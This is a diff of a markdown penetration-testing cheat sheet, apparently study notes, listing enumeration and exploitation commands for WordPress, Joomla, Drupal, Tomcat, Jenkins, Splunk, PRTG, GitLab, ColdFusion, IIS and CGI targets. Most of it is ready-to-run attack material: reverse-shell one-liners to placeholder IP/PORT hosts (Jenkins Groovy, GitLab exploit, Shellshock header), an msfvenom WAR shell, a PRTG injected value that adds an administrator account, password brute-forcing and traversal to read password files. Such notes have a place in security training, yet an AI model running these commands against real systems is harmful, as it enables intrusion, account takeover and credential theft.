@@ -66,35 +66,48 @@ All three follow the same shape: fingerprint via `robots.txt`, page source (`cur
 - .NET DLLs: `Get-FileMetaData` to confirm .NET framework version, then open directly in **dnSpy** to read decompiled C#/VB source: connection strings and hardcoded passwords in controller classes are usually sitting in plain sight.
 
 ## Tools & Commands
-```
 ### Discovery
+
+```
 sudo nmap -p 80,443,8000,8080,8180,8888,10000 --open -oA web_discovery -iL scope_list
 eyewitness --web -x web_discovery.xml -d outdir
 cat web_discovery.xml | ./aquatone -nmap
 printf "%s\t%s\n\n" "$IP" "host1 host2" | sudo tee -a /etc/hosts
+```
 
 ### WordPress
+
+```
 curl -s http://target | grep WordPress
 sudo wpscan --url http://target --enumerate --api-token <token>
 sudo wpscan --password-attack xmlrpc -t 20 -U john -P rockyou.txt --url http://target
 # Theme Editor RCE (admin access required): add system($_GET['x']); to an inactive theme's 404.php
+```
 
 ### Joomla
+
+```
 curl -s https://developer.joomla.org/stats/cms_version | python3 -m json.tool
 curl -s http://target/administrator/manifests/files/joomla.xml | xmllint --format -
 sudo pip3 install droopescan && droopescan scan joomla --url http://target
 sudo python3 joomla-brute.py -u http://target -w http_default_pass.txt -usr admin
 python2 joomla_dir_trav.py --url http://target/administrator/ --username admin --password admin --dir /  # CVE-2019-10945
+```
 
 ### Drupal
+
+```
 curl -s http://target | grep Drupal
 curl -s http://target/CHANGELOG.txt | grep -m2 ""
 droopescan scan drupal -u http://target
 python2.7 drupalgeddon.py -t http://target -u hacker -p pwnd          # CVE-2014-3704
 python3 drupalgeddon2.py                                               # CVE-2018-7600
 # msf: exploit/multi/http/drupal_drupageddon3                          # CVE-2018-7602, needs DRUPAL_SESSION cookie
+```
 
 ### Tomcat
+
+```
 gobuster dir -u http://target:8180/ -w directory-list-2.3-small.txt
 # msf: auxiliary/scanner/http/tomcat_mgr_login  (set STOP_ON_SUCCESS true)
 msfvenom -p java/jsp_shell_reverse_tcp LHOST=IP LPORT=PORT -f war > backup.war
@@ -103,47 +116,74 @@ nmap -sV -p 8009,8080 target                                           # AJP/Gho
 python2.7 tomcat-ajp.lfi.py target -p 8009 -f WEB-INF/web.xml          # CVE-2020-1938
 ffuf -w common.txt -u http://target:8080/cgi/FUZZ.bat                  # CVE-2019-0232 CGI discovery
 http://target:8080/cgi/welcome.bat?&dir                                # command injection via & separator
+```
 
 ### Jenkins
+
+```
 http://target:8000/script                                              # Script Console
 # Groovy bash reverse shell:
 r = Runtime.getRuntime(); p = r.exec(["/bin/bash","-c","exec 5<>/dev/tcp/IP/PORT;cat <&5 | while read line; do $line 2>&5 >&5; done"] as String[]); p.waitFor()
+```
 
 ### Splunk
+
+```
 sudo nmap -sV target                                                   # ports 8000/8089
 tar -cvzf updater.tar.gz splunk_shell/                                  # custom scripted-input app
 # upload via Settings > Apps > Install app from file -> auto-enables -> reverse shell fires
+```
 
 ### PRTG
+
+```
 curl -s http://target:8080/index.htm -A "Mozilla/5.0..." | grep version
 # Setup > Account Settings > Notifications > Add new > EXECUTE PROGRAM > outfile.ps1
 # Parameter: test.txt;net user x Pwn3d! /add;net localgroup administrators x /add    (CVE-2018-9276)
 sudo crackmapexec smb target -u newuser -p NewPass!                    # verify local admin
+```
 
 ### osTicket / GitLab
+
+```
 sudo python3 dehashed.py -q company.local -p                           # cleartext cred OSINT
 ./gitlab_userenum.sh --url http://target:8081/ --userlist users.txt
 python3 gitlab_13_10_2_rce.py -t http://target:8081 -u user -p pass -c 'bash -i >&/dev/tcp/IP/PORT 0>&1'
+```
 
 ### ColdFusion
+
+```
 searchsploit adobe coldfusion
 python2 14641.py target 8500 "../../../../../../ColdFusion8/lib/password.properties"   # CVE-2010-2861
 python3 50057.py                                                       # CVE-2009-2265 FCKeditor upload RCE
+```
 
 ### IIS Tilde
+
+```
 java -jar iis_shortname_scanner.jar 0 5 http://target/
 egrep -r ^prefix /usr/share/wordlists/* | sed 's/^[^:]*://' > /tmp/list.txt
 gobuster dir -u http://target/ -w /tmp/list.txt -x .aspx,.asp
+```
 
 ### LDAP
+
+```
 ldapsearch -H ldap://host:389 -D "cn=admin,dc=example,dc=com" -w secret -b "ou=people,dc=example,dc=com" "(mail=x@y.com)"
 # auth bypass test: username=* password=anything (or vice versa)
+```
 
 ### Binary credential extraction
+
+```
 gdb ./binary -> set disassembly-flavor intel -> disas main -> b *<addr of SQLDriverConnect call> -> run
 Get-FileMetaData .\Something.dll                                       # confirm .NET, then open in dnSpy
+```
 
 ### CGI / Shellshock
+
+```
 gobuster dir -u http://target/cgi-bin/ -w small.txt -x cgi
 curl -H 'User-Agent: () { :; }; /bin/bash -i >& /dev/tcp/IP/PORT 0>&1' http://target/cgi-bin/access.cgi
 ```
